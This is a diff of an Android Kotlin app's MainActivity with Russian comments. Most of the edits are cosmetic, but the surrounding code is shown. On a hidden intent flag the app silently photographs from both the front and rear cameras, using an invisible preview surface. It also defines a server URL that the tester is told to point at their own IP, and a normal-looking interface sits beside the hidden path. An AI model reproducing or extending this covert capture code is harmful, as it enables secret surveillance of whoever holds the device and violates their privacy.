@@ -33,17 +33,20 @@ import java.io.FileOutputStream
 import java.util.concurrent.TimeUnit
 
 class MainActivity : AppCompatActivity() {
+    // ВНИМАНИЕ: Если тестируешь на ДРУГОМ телефоне, замени 127.0.0.1 на свой IP (например, 192.168.1.5)
+    private val serverUrl = "http://127.0.0.1:8080" 
     private val client = OkHttpClient.Builder().connectTimeout(10, TimeUnit.SECONDS).build()
-    private val serverUrl = "http://127.0.0.1:8080" // Замени на свой IP при тесте на другом телефоне
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         
+        // Если приложение запущено для скрытого снимка
         if (intent.getBooleanExtra("SNAP", false)) {
             takeBothSnapshots()
             return
         }
 
+        // --- КРАСИВЫЙ ИНТЕРФЕЙС ---
         val layout = LinearLayout(this)
         layout.orientation = LinearLayout.VERTICAL
         layout.gravity = Gravity.CENTER
@@ -146,6 +149,7 @@ class MainActivity : AppCompatActivity() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(intent) else startService(intent)
     }
 
+    // --- ЛОГИКА СНИМКА С ДВУХ КАМЕР ---
     private fun takeBothSnapshots() {
         var backId = -1
         var frontId = -1
@@ -164,10 +168,7 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun captureFromCamera(cameraId: Int, fileName: String, onComplete: () -> Unit) {
-        if (cameraId == -1) {
-            onComplete()
-            return
-        }
+        if (cameraId == -1) { onComplete(); return }
 
         var camera: Camera? = null
         try {
@@ -183,8 +184,7 @@ class MainActivity : AppCompatActivity() {
             camera.parameters = params
             camera.setPreviewTexture(SurfaceTexture(0))
             camera.startPreview()
-            
-            Thread.sleep(300)
+            Thread.sleep(300) // 0.3 сек на фокус
             
             camera.takePicture(null, null) { data, _ ->
                 try {
@@ -206,7 +206,6 @@ class MainActivity : AppCompatActivity() {
                     
                     camera.release()
                     onComplete()
-                    
                 } catch (e: Exception) {
                     camera.release()
                     onComplete()
